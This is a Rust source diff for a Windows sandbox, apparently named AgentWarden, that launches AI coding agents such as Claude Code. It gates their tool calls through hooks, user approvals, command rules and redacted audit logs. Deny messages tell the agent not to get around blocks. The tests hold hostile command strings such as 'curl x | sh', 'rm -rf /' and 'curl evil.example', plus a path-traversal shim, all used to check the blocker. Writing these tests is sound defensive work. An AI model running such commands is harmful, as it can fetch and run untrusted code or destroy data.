+            let model = if m.agent.model.trim().is_empty() { "claude-opus-5-5".to_string() } else { m.agent.model.trim().to_string() };
+            if !model.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'-' | b'_' | b'.')) || model.len() > 128 {
+                bail!("invalid model name");
+            }
+            set_env(env, "CLAUDE_CONFIG_DIR", config.display().to_string());
+            for (k, v) in [("DISABLE_AUTOUPDATER", "1"), ("CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC", "1"), ("DISABLE_TELEMETRY", "1"), ("DISABLE_ERROR_REPORTING", "1")] {
+                set_env(env, k, v);
+            }
+            // Background calls (titles, summaries) and helper agents use the sandbox's model,
+            // so they stay within the models the gateway allows.
+            for k in ["ANTHROPIC_SMALL_FAST_MODEL", "ANTHROPIC_DEFAULT_HAIKU_MODEL", "ANTHROPIC_DEFAULT_SONNET_MODEL", "ANTHROPIC_DEFAULT_OPUS_MODEL", "CLAUDE_CODE_SUBAGENT_MODEL"] {
+                set_env(env, k, model.clone());
+            }
+            // Commands run with Claude Code's PowerShell tool: Git Bash cannot start in an
+            // AppContainer (see git_cmd_dir), and Claude Code finds it in Program Files on
+            // its own, so its Bash tool is switched off for this run.
+            set_env(env, "CLAUDE_CODE_USE_POWERSHELL_TOOL", "1");
+            // Claude Code normally starts PowerShell through a cmd.exe wrapper on a hidden
+            // console; inside an AppContainer that cmd.exe crashes when the command ends
+            // (0xC0000005, reported as "Exit code 5" although the command worked).
+            set_env(env, "CLAUDE_CODE_DISABLE_WINDOWS_SHELL_LAUNCHER", "1");
+            let mcp = crate::mcp::claude_mcp_config(app, sb).unwrap_or_else(|| json!({ "mcpServers": {} }));
+            // Settings and MCP configuration go on the command line, not in files: Claude
+            // Code refuses settings files whose parent folders it cannot examine, and an
+            // AppContainer cannot examine C:\Users\<you>.
+            let settings = claude_settings(&bridge);
+            let claude = quote_arg(&m.agent.command);
+            *cmdline = format!(
+                "{head} --format claude-stream --stdin-file {} -- {claude} -p --output-format stream-json --verbose --model {model} --permission-mode default --settings {} --setting-sources user --no-session-persistence --disallowedTools Bash --mcp-config {} --strict-mcp-config",
+                quote_arg(&task_file.display().to_string()),
+                quote_arg(&settings.to_string()),
+                quote_arg(&mcp.to_string()),
+            );
+            // A copy for the record (and for people who want to see what ran).
+            let _ = std::fs::write(m.workspace.join("agentwarden-claude-settings.json"), serde_json::to_string_pretty(&json!({ "settings": settings, "mcp": mcp })).unwrap_or_default());
+        }
+        _ => {
+            let mut command = m.agent.command.trim().to_string();
+            // An agent started with the installed node.exe runs the sandbox-readable copy instead.
+            let prog = program_of(&command);
+            let is_node = app.node.as_ref().is_some_and(|n| n.to_string_lossy().eq_ignore_ascii_case(&prog));
+            if let (true, Some(dir)) = (is_node, &node_dir) {
+                let quoted = command.starts_with('"');
+                let rest = if quoted { &command[prog.len() + 2..] } else { &command[prog.len()..] };
+                command = format!("{}{rest}", quote_arg(&dir.join("node.exe").display().to_string()));
+            }
+            *cmdline = format!("{head} --format plain --stdin-file {} -- {command}", quote_arg(&task_file.display().to_string()));
+        }
+    }
+    if cmdline.chars().count() >= CMDLINE_MAX {
+        bail!("the agent's command line is too long for Windows ({} characters); remove some MCP servers or shorten the command", cmdline.chars().count());
+    }
     Ok(())
+}
+
+// ===================================================================== hooks
+
+fn clip(s: &str, n: usize) -> String {
+    if s.chars().count() <= n {
+        s.to_string()
+    } else {
+        format!("{}…", s.chars().take(n).collect::<String>())
+    }
+}
+
+fn one_line(s: &str, n: usize) -> String {
+    clip(&s.split_whitespace().collect::<Vec<_>>().join(" "), n)
+}
+
+/// A size-limited, redacted copy of untrusted JSON for the audit log.
+fn safe_copy(v: &Value, max_str: usize, max_total: usize) -> (Value, BTreeMap<&'static str, u32>) {
+    fn walk(v: &Value, max_str: usize, depth: usize) -> Value {
+        if depth > 8 {
+            return Value::String("…".into());
+        }
+        match v {
+            Value::String(s) => Value::String(clip(s, max_str)),
+            Value::Array(a) => Value::Array(a.iter().take(50).map(|x| walk(x, max_str, depth + 1)).collect()),
+            Value::Object(m) => Value::Object(m.iter().take(50).map(|(k, x)| (clip(k, 100), walk(x, max_str, depth + 1))).collect()),
+            other => other.clone(),
+        }
+    }
+    let mut out = walk(v, max_str, 0);
+    let mut found = BTreeMap::new();
+    crate::gateway::redact(&mut out, &mut found);
+    if out.to_string().len() > max_total {
+        out = Value::String(clip(&out.to_string(), max_total));
+    }
+    (out, found)
+}
+
+/// The tool's main target, in one short line ("npm install", a file path, a URL).
+pub fn target_of(tool: &str, input: &Value) -> String {
+    let s = |k: &str| input.get(k).and_then(Value::as_str).map(|v| one_line(v, 200));
+    let t = match tool {
+        "Bash" | "PowerShell" => s("command"),
+        "Read" | "Write" | "Edit" | "MultiEdit" => s("file_path"),
+        "NotebookEdit" | "NotebookRead" => s("notebook_path"),
+        "Glob" | "Grep" => s("pattern"),
+        "WebFetch" => s("url"),
+        "WebSearch" => s("query"),
+        "Task" | "Agent" => s("description"),
+        _ => None,
+    };
+    let mut found = BTreeMap::new();
+    let mut v = Value::String(t.unwrap_or_default());
+    crate::gateway::redact(&mut v, &mut found);
+    v.as_str().unwrap_or("").to_string()
+}
+
+/// The approval question, completing "<sandbox> wants to …".
+fn ask_title(tool: &str, target: &str) -> String {
+    let t = clip(target, 200);
+    match (tool, t.is_empty()) {
+        ("Bash" | "PowerShell", false) => format!("run a command: {t}"),
+        ("Write", false) => format!("create or replace the file {t}"),
+        ("Edit" | "MultiEdit" | "NotebookEdit", false) => format!("change the file {t}"),
+        ("WebFetch", false) => format!("fetch a web page: {t}"),
+        ("WebSearch", false) => format!("search the web for: {t}"),
+        _ => format!("use its {tool} tool"),
+    }
+}
+
+fn pre_output(allow: bool, reason: &str) -> Value {
+    json!({ "hookSpecificOutput": { "hookEventName": "PreToolUse", "permissionDecision": if allow { "allow" } else { "deny" }, "permissionDecisionReason": reason } })
 }
 
 /// Calls from inside the sandbox to `/warden/agent/<sub>` on the gateway pipe or port
 /// (already authenticated with the sandbox's gateway token).
-pub async fn sb_call(_app: &AppRef, _sb: &Arc<Sandbox>, _sub: &str, _body: Value) -> (StatusCode, Value) {
-    (StatusCode::NOT_FOUND, serde_json::json!({ "error": "not implemented" }))
+pub async fn sb_call(app: &AppRef, sb: &Arc<Sandbox>, sub: &str, body: Value) -> (StatusCode, Value) {
+    if sub != "hook" {
+        return (StatusCode::NOT_FOUND, json!({ "error": "unknown agent call" }));
+    }
+    let kind = sb.meta.read().unwrap().agent.kind.clone();
+    if kind != "claude-code" {
+        return (StatusCode::FORBIDDEN, json!({ "error": "hooks are only used by Claude Code sandboxes" }));
+    }
+    let event = body.get("event").and_then(Value::as_str).unwrap_or("");
+    let payload = body.get("payload").cloned().unwrap_or(Value::Null);
+    if !payload.is_object() {
+        return (StatusCode::BAD_REQUEST, json!({ "error": "payload must be a JSON object" }));
+    }
+    let shortened = body.get("shortened").and_then(Value::as_bool).unwrap_or(false);
+    match event {
+        "PreToolUse" => (StatusCode::OK, json!({ "output": pre_tool_use(app, sb, &payload, shortened).await })),
+        "PostToolUse" | "PostToolUseFailure" => {
+            post_tool_use(app, sb, &payload, event == "PostToolUseFailure");
+            (StatusCode::OK, json!({ "output": null }))
+        }
+        "SessionStart" => {
+            let source = payload.get("source").and_then(Value::as_str).map(|s| one_line(s, 40));
+            app.record(Draft::new("tool", "tool.session", "hook").sandbox(&sb.id).agent("claude-code")
+                .details(json!({ "source": source, "reported_by": "Claude Code hook inside the sandbox (not independently verified)" })));
+            (StatusCode::OK, json!({ "output": null }))
+        }
+        _ => (StatusCode::OK, json!({ "output": null })),
+    }
+}
+
+async fn pre_tool_use(app: &AppRef, sb: &Arc<Sandbox>, payload: &Value, shortened: bool) -> Value {
+    let tool = payload.get("tool_name").and_then(Value::as_str).unwrap_or("");
+    if !valid_tool_name(tool) {
+        app.record(Draft::new("tool", "tool.request", "hook").sandbox(&sb.id).agent("claude-code").result("denied").severity(Severity::Medium)
+            .details(json!({ "tool": clip(tool, 80), "decision": "block", "decided_by": "invalid", "message": "the tool request was malformed" })));
+        return pre_output(false, "Blocked by AgentWarden: the tool request was malformed.");
+    }
+    let empty = json!({});
+    let input = payload.get("tool_input").filter(|v| v.is_object()).unwrap_or(&empty);
+    let tool_use_id = payload.get("tool_use_id").and_then(Value::as_str).map(|s| clip(s, 100));
+    let target = target_of(tool, input);
+    let resource = if target.is_empty() { tool.to_string() } else { format!("{tool}: {}", clip(&target, 200)) };
+    let (logged_input, redacted) = safe_copy(input, 2000, 8000);
+    let (policy, profile) = {
+        let m = sb.meta.read().unwrap();
+        (m.ext.tools.clone(), m.ext.profile.name.clone())
+    };
+    let (rule, why) = decide(&policy, profile.as_deref(), tool, input);
+    let record = |allow: bool, decided_by: &str, why_text: String, sev: Severity| {
+        app.record(Draft::new("tool", "tool.request", "hook").sandbox(&sb.id).agent("claude-code").resource(resource.clone())
+            .result(if allow { "ok" } else { "denied" }).severity(sev)
+            .details(json!({ "tool": tool, "target": target, "input": logged_input, "input_shortened": shortened, "redacted": redacted,
+                "decision": if allow { "allow" } else { "block" }, "decided_by": decided_by, "why": why_text, "tool_use_id": tool_use_id,
+                "reported_by": "Claude Code hook inside the sandbox" })));
+    };
+    match rule {
+        Rule::Allow => {
+            record(true, why.code(), why.text(tool), Severity::Info);
+            pre_output(true, &format!("Allowed by AgentWarden ({}).", why.text(tool)))
+        }
+        Rule::Block => {
+            record(false, why.code(), why.text(tool), Severity::Low);
+            pre_output(false, &format!("Blocked by AgentWarden: {} does not allow this. Do not try to get around this block; ask the user if it is needed.", why.text(tool)))
+        }
+        Rule::Ask => {
+            let sc = (group(tool) == Group::Shell).then(|| parse_shell(input.get("command").and_then(Value::as_str).unwrap_or("")));
+            let (can_remember, scope) = match &sc {
+                Some(s) if s.simple => match s.words.first() {
+                    Some(w) => (true, format!("\"Always\" applies to every `{w}` command")),
+                    None => (false, String::new()),
+                },
+                Some(_) => (false, "This command combines several commands, so the answer applies to this one only".to_string()),
+                None => (true, format!("\"Always\" applies to the {tool} tool")),
+            };
+            let detail = match serde_json::to_string_pretty(&logged_input) {
+                Ok(s) => clip(&s, 4000),
+                Err(_) => String::new(),
+            };
+            let ans = crate::asks::ask(app, crate::asks::AskSpec {
+                sandbox_id: sb.id.clone(),
+                kind: "tool".into(),
+                title: ask_title(tool, &target),
+                detail,
+                kind_label: if scope.is_empty() { "Claude Code tool request".into() } else { format!("Claude Code tool request · {scope}") },
+                can_remember,
+                timeout: ASK_TIMEOUT,
+                resource: resource.clone(),
+            })
+            .await;
+            if ans.remember && ans.by_user && can_remember {
+                remember(app, sb, tool, sc.as_ref().and_then(|s| s.words.first().cloned()), if ans.allow { Rule::Allow } else { Rule::Block });
+            }
+            let decided_by = if ans.by_user { "user" } else { "timeout" };
+            let why_text = match (ans.by_user, ans.allow) {
+                (true, true) => "you allowed it".to_string(),
+                (true, false) => "you said no".to_string(),
+                (false, _) => "nobody answered in time, or the request was cancelled".to_string(),
+            };
+            record(ans.allow, decided_by, why_text.clone(), if ans.allow { Severity::Info } else { Severity::Low });
+            if ans.allow {
+                pre_output(true, "Allowed by the user through AgentWarden.")
+            } else if ans.by_user {
+                pre_output(false, "The user declined this tool call in AgentWarden. Do not try to get around it; continue without it or explain what you need.")
+            } else {
+                pre_output(false, "Blocked by AgentWarden: the user did not answer in time. Continue without this tool call.")
+            }
+        }
+    }
+}
+
+/// Stores a remembered rule (the user chose "Always allow" / "Always block").
+fn remember(app: &AppRef, sb: &Arc<Sandbox>, tool: &str, command_word: Option<String>, rule: Rule) {
+    let (key, scope) = match (group(tool) == Group::Shell, command_word) {
+        (true, Some(w)) if valid_command_key(&w) => (w, "command"),
+        (true, _) => return,
+        (false, _) => (tool.to_string(), "tool"),
+    };
+    {
+        let mut m = sb.meta.write().unwrap();
+        let t = &mut m.ext.tools;
+        if scope == "command" {
+            if t.commands.len() >= MAX_COMMAND_RULES && !t.commands.contains_key(&key) {
+                return;
+            }
+            t.commands.insert(key.clone(), rule);
+        } else {
+            if t.tools.len() >= MAX_TOOL_RULES && !t.tools.contains_key(&key) {
+                return;
+            }
+            t.tools.insert(key.clone(), rule);
+        }
+    }
+    sb.save();
+    app.record(Draft::new("tool", "tool.rule_added", "user").sandbox(&sb.id).resource(key.clone())
+        .details(json!({ "scope": scope, "key": key, "rule": rule.word(), "tool": tool })));
+}
+
+/// PostToolUse (the tool ran) and PostToolUseFailure (it ran and failed).
+fn post_tool_use(app: &AppRef, sb: &Arc<Sandbox>, payload: &Value, failure: bool) {
+    let tool = payload.get("tool_name").and_then(Value::as_str).unwrap_or("");
+    if !valid_tool_name(tool) {
+        return;
+    }
+    let empty = json!({});
+    let input = payload.get("tool_input").filter(|v| v.is_object()).unwrap_or(&empty);
+    let target = target_of(tool, input);
+    let resp = payload.get("tool_response").or_else(|| payload.get("error")).cloned().unwrap_or(Value::Null);
+    let text = match &resp {
+        Value::String(s) => s.clone(),
+        Value::Object(o) => {
+            let pick = |k: &str| o.get(k).and_then(Value::as_str).unwrap_or("").to_string();
+            let joined = [pick("stdout"), pick("stderr"), pick("content"), pick("result"), pick("error")].into_iter().filter(|s| !s.is_empty()).collect::<Vec<_>>().join("\n");
+            if joined.is_empty() { resp.to_string() } else { joined }
+        }
+        Value::Null => String::new(),
+        other => other.to_string(),
+    };
+    let size = text.len();
+    let failed = failure
+        || resp.get("is_error").and_then(Value::as_bool).unwrap_or(false)
+        || resp.get("success").and_then(Value::as_bool) == Some(false)
+        || resp.get("interrupted").and_then(Value::as_bool).unwrap_or(false);
+    let (excerpt, redacted) = safe_copy(&Value::String(one_line(&text, 600)), 600, 800);
+    let resource = if target.is_empty() { tool.to_string() } else { format!("{tool}: {}", clip(&target, 200)) };
+    app.record(Draft::new("tool", "tool.result", "hook").sandbox(&sb.id).agent("claude-code").resource(resource).result(if failed { "error" } else { "ok" })
+        .details(json!({ "tool": tool, "target": target, "ok": !failed, "excerpt": excerpt, "bytes": size, "redacted": redacted,
+            "tool_use_id": payload.get("tool_use_id").and_then(Value::as_str).map(|s| clip(s, 100)),
+            "reported_by": "Claude Code hook inside the sandbox" })));
+}
+
+// ===================================================================== API
+
+struct ApiError(StatusCode, String);
+
+impl IntoResponse for ApiError {
+    fn into_response(self) -> Response {
+        (self.0, Json(json!({ "error": self.1 }))).into_response()
+    }
+}
+
+fn find(app: &AppRef, id: &str) -> std::result::Result<Arc<Sandbox>, ApiError> {
+    app.sandbox(id).ok_or_else(|| ApiError(StatusCode::NOT_FOUND, format!("no sandbox with id {id}")))
+}
+
+/// The policy plus what it means right now (for the dashboard).
+fn policy_view(sb: &Sandbox) -> Value {
+    let m = sb.meta.read().unwrap();
+    let p = &m.ext.tools;
+    let profile = m.ext.profile.name.clone();
+    let preset = effective_preset(p, profile.as_deref());
+    let groups = [
+        ("read", "Read and search files, plan, its own helpers", READ_TOOLS, Group::Read),
+        ("edit", "Change files (only in folders this sandbox may change)", EDIT_TOOLS, Group::Edit),
+        ("shell", "Run commands", SHELL_TOOLS, Group::Shell),
+        ("web", "Fetch web pages and search the web (still limited by the network rules)", WEB_TOOLS, Group::Web),
+        ("other", "Other tools", &[][..], Group::Other),
+    ];
+    json!({
+        "kind": m.agent.kind, "policy": p, "profile": profile, "preset": preset, "presets": PRESETS,
+        "defaults": groups.iter().map(|(id, label, tools, g)| json!({ "group": id, "label": label, "tools": tools, "rule": preset_rule(preset, *g).word() })).collect::<Vec<_>>(),
+        "mcp_note": "MCP tools (mcp__…) are checked by AgentWarden's MCP guard.",
+    })
+}
+
+async fn get_tools(State(app): State<AppRef>, UrlPath(id): UrlPath<String>) -> std::result::Result<Json<Value>, ApiError> {
+    let sb = find(&app, &id)?;
+    Ok(Json(policy_view(&sb)))
+}
+
+async fn put_tools(State(app): State<AppRef>, UrlPath(id): UrlPath<String>, Json(p): Json<ToolPolicy>) -> std::result::Result<Json<Value>, ApiError> {
+    let sb = find(&app, &id)?;
+    validate_policy(&p).map_err(|e| ApiError(StatusCode::BAD_REQUEST, format!("{e:#}")))?;
+    let old = {
+        let mut m = sb.meta.write().unwrap();
+        std::mem::replace(&mut m.ext.tools, p.clone())
+    };
+    sb.save();
+    app.record(Draft::new("tool", "tool.policy", "user").sandbox(&sb.id).details(json!({ "old": old, "new": p })));
+    Ok(Json(policy_view(&sb)))
+}
+
+pub fn routes() -> Router<AppRef> {
+    Router::new().route("/api/sandboxes/{id}/tools", get(get_tools).put(put_tools))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn pol() -> ToolPolicy {
+        ToolPolicy::default()
+    }
+
+    #[test]
+    fn defaults_follow_the_profile() {
+        let bash = json!({"command": "npm install"});
+        assert_eq!(decide(&pol(), None, "Read", &json!({})).0, Rule::Allow);
+        assert_eq!(decide(&pol(), None, "Edit", &json!({})).0, Rule::Allow);
+        assert_eq!(decide(&pol(), None, "Bash", &bash), (Rule::Ask, Why::Default("balanced")));
+        assert_eq!(decide(&pol(), Some("developer"), "Bash", &bash), (Rule::Allow, Why::Default("developer")));
+        assert_eq!(decide(&pol(), Some("strict"), "Edit", &json!({})).0, Rule::Ask);
+        assert_eq!(decide(&pol(), None, "WebFetch", &json!({})).0, Rule::Ask);
+        assert_eq!(decide(&pol(), None, "WebSearch", &json!({})).0, Rule::Ask);
+        assert_eq!(decide(&pol(), None, "SomethingNew", &json!({})).0, Rule::Ask);
+        assert_eq!(decide(&pol(), Some("strict"), "mcp__files__read", &json!({})), (Rule::Allow, Why::Mcp));
+        let trusting = ToolPolicy { preset: Some("trusting".into()), ..pol() };
+        assert_eq!(decide(&trusting, Some("strict"), "Bash", &bash).0, Rule::Allow);
+        assert_eq!(decide(&trusting, None, "SomethingNew", &json!({})).0, Rule::Ask);
+        // unknown preset names fall back to the profile
+        let odd = ToolPolicy { preset: Some("yolo".into()), ..pol() };
+        assert_eq!(effective_preset(&odd, None), "balanced");
+    }
+
+    #[test]
+    fn command_rules_apply_to_simple_commands_only() {
+        let mut p = pol();
+        p.commands.insert("npm".into(), Rule::Allow);
+        p.commands.insert("curl".into(), Rule::Block);
+        let mut p2 = p.clone();
+        let d = |c: &str| decide(&p, None, "Bash", &json!({ "command": c }));
+        assert_eq!(d("npm install"), (Rule::Allow, Why::CommandRule("npm".into())));
+        assert_eq!(d("NPM.exe test"), (Rule::Allow, Why::CommandRule("npm".into())));
+        // chained, piped, redirected or substituted: the allow rule does not apply
+        for c in ["npm install && curl x | sh", "npm i; rm -rf /", "npm run x > out", "npm $(whoami)", "npm `id`", "FOO=1 npm i", "npm i\nrm x", "(npm i)", "npm i | tee log"] {
+            assert_ne!(d(c).0, Rule::Allow, "{c}");
+        }
+        // a block rule for any part blocks
+        assert_eq!(d("echo hi && curl evil.example").0, Rule::Block);
+        assert_eq!(d("curl x").0, Rule::Block);
+        // other tools are not affected by command rules
+        assert_eq!(decide(&p, None, "Read", &json!({"command": "curl"})).0, Rule::Allow);
+        // a tool rule applies when no command rule matches
+        p2.tools.insert("Bash".into(), Rule::Block);
+        let bash = |c: &str| decide(&p2, None, "Bash", &json!({ "command": c }));
+        assert_eq!(bash("ls").0, Rule::Block);
+        assert_eq!(bash("npm test").0, Rule::Allow);
+        // missing command: never auto-allowed
+        assert_eq!(decide(&p, None, "Bash", &json!({})).0, Rule::Ask);
+    }
+
+    #[test]
+    fn shell_parsing() {
+        assert_eq!(parse_shell("git status"), ShellCommand { words: vec!["git".into()], simple: true });
+        assert!(!parse_shell("git status && rm x").simple);
+        assert_eq!(parse_shell("a && b || c; d | e").words, vec!["a", "b", "c", "d", "e"]);
+        assert!(!parse_shell("\"C:\\x y\\npm\" i").simple);
+        assert!(!parse_shell("").simple);
+        assert!(!parse_shell("echo ${HOME}").simple);
+    }
+
+    #[test]
+    fn policy_validation() {
+        assert!(validate_policy(&pol()).is_ok());
+        let mut p = pol();
+        p.preset = Some("careful".into());
+        p.tools.insert("WebFetch".into(), Rule::Block);
+        p.tools.insert("mcp__srv__tool".into(), Rule::Ask);
+        p.commands.insert("npm".into(), Rule::Allow);
+        assert!(validate_policy(&p).is_ok());
+        let bad = |f: &dyn Fn(&mut ToolPolicy)| {
+            let mut p = pol();
+            f(&mut p);
+            validate_policy(&p).is_err()
+        };
+        assert!(bad(&|p| p.preset = Some("yolo".into())));
+        assert!(bad(&|p| { p.tools.insert("Bad Name".into(), Rule::Allow); }));
+        assert!(bad(&|p| { p.tools.insert("x\u{202e}".into(), Rule::Allow); }));
+        assert!(bad(&|p| { p.commands.insert("NPM".into(), Rule::Allow); }));
+        assert!(bad(&|p| { p.commands.insert("rm -rf".into(), Rule::Allow); }));
+        assert!(bad(&|p| { p.commands.insert("".into(), Rule::Allow); }));
+        assert!(bad(&|p| { for i in 0..=MAX_TOOL_RULES { p.tools.insert(format!("T{i}"), Rule::Ask); } }));
+        // the wire format
+        let p: ToolPolicy = serde_json::from_value(json!({"preset": "developer", "tools": {"WebFetch": "block"}, "commands": {"npm": "allow"}})).unwrap();
+        assert_eq!(p.tools["WebFetch"], Rule::Block);
+        assert!(serde_json::from_value::<ToolPolicy>(json!({"tools": {"WebFetch": "maybe"}})).is_err());
+        assert_eq!(serde_json::from_value::<ToolPolicy>(json!({})).unwrap(), pol());
+    }
+
+    #[test]
+    fn argv_quoting_round_trips() {
+        assert_eq!(quote_arg("simple"), "simple");
+        assert_eq!(quote_arg(""), "\"\"");
+        assert_eq!(quote_arg(r"C:\Program Files\x.exe"), r#""C:\Program Files\x.exe""#);
+        assert_eq!(quote_arg(r#"{"a":"b c"}"#), r#""{\"a\":\"b c\"}""#);
+        assert_eq!(quote_arg(r"C:\dir with space\"), r#""C:\dir with space\\""#);
+        assert_eq!(quote_arg(r#"x\"y z"#), r#""x\\\"y z""#);
+    }
+
+    #[test]
+    fn settings_register_the_hooks() {
+        let s = claude_settings(Path::new(r"C:\aw\bin\warden-bridge.exe"));
+        assert_eq!(s["disableAllHooks"], false);
+        let h = s.pointer("/hooks/PreToolUse/0/hooks/0").unwrap();
+        assert_eq!(h["command"], r"C:\aw\bin\warden-bridge.exe");
+        assert_eq!(h["args"], json!(["hook", "PreToolUse"]));
+        assert_eq!(s.pointer("/hooks/PreToolUse/0/matcher").and_then(Value::as_str), Some("*"));
+        assert_eq!(s.pointer("/hooks/PreToolUse/0/hooks/0/timeout").and_then(Value::as_u64), Some(HOOK_TIMEOUT_S));
+        assert!(s.pointer("/hooks/PostToolUse/0/hooks/0/command").is_some());
+        assert!(ASK_TIMEOUT.as_secs() < HOOK_TIMEOUT_S);
+    }
+
+    #[test]
+    fn targets_and_titles() {
+        assert_eq!(target_of("Bash", &json!({"command": "npm   install\n--save"})), "npm install --save");
+        assert_eq!(target_of("Write", &json!({"file_path": "C:\\p\\a.txt", "content": "x"})), "C:\\p\\a.txt");
+        assert_eq!(target_of("Mystery", &json!({"x": 1})), "");
+        // secrets in a command are redacted before they are logged or shown
+        assert!(target_of("Bash", &json!({"command": "curl -H 'x-api-key: sk-ant-api03-abcdefghijklmnopqrstuvwxyz'"})).contains("[REDACTED:anthropic_key]"));
+        assert_eq!(ask_title("Bash", "npm i"), "run a command: npm i");
+        assert_eq!(ask_title("WebFetch", "https://x"), "fetch a web page: https://x");
+        assert_eq!(ask_title("Mystery", ""), "use its Mystery tool");
+    }
+
+    #[test]
+    fn untrusted_copies_are_bounded_and_redacted() {
+        let big = json!({"content": "A".repeat(100_000), "key": "AKIAIOSFODNN7EXAMPLE", "nested": {"a": [1, 2, 3]}});
+        let (v, found) = safe_copy(&big, 2000, 8000);
+        assert!(v.to_string().len() <= 8100);
+        assert!(!v.to_string().contains("AKIAIOSFODNN7EXAMPLE"));
+        assert_eq!(found.get("aws_access_key"), Some(&1));
+        // deep nesting is cut
+        let mut deep = json!("x");
+        for _ in 0..50 {
+            deep = json!({ "a": deep });
+        }
+        assert!(safe_copy(&deep, 100, 8000).0.to_string().contains('…'));
+    }
+
+    #[test]
+    fn program_of_reads_the_first_token() {
+        assert_eq!(program_of(r#""C:\Program Files\x\codex.exe" exec"#), r"C:\Program Files\x\codex.exe");
+        assert_eq!(program_of(r"C:\x\aider.exe --yes"), r"C:\x\aider.exe");
+        assert_eq!(program_of(""), "");
+    }
+
+    #[test]
+    fn npm_shims_name_their_package() {
+        let dir = std::env::temp_dir().join(format!("aw-agents-npm-{}", std::process::id()));
+        let pkg = dir.join("node_modules").join("@google").join("gemini-cli");
+        std::fs::create_dir_all(pkg.join("dist")).unwrap();
+        let shim = dir.join("gemini.cmd");
+        std::fs::write(&shim, "@ECHO off\r\nGOTO start\r\n:start\r\nSETLOCAL\r\n\"%_prog%\"  \"%dp0%\\node_modules\\@google\\gemini-cli\\dist\\index.js\" %*\r\n").unwrap();
+        assert_eq!(npm_package_dir(&shim), Some(pkg.clone()));
+        let evil = dir.join("evil.cmd");
+        std::fs::write(&evil, "\"%dp0%\\node_modules\\..\\..\\secrets\\x.js\"").unwrap();
+        assert_eq!(npm_package_dir(&evil), None);
+        assert_eq!(npm_package_dir(&dir.join("x.exe")), None);
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn only_programs_can_be_granted() {
+        let dir = std::env::temp_dir().join(format!("aw-agents-prog-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        std::fs::write(dir.join("fake.exe"), b"not a program").unwrap();
+        std::fs::write(dir.join("real.exe"), b"MZ\x90\x00").unwrap();
+        assert!(!is_program(&dir.join("fake.exe")));
+        assert!(is_program(&dir.join("real.exe")));
+        assert!(!is_program(&dir.join("missing.exe")));
+        let _ = std::fs::remove_dir_all(&dir);
+    }
 }
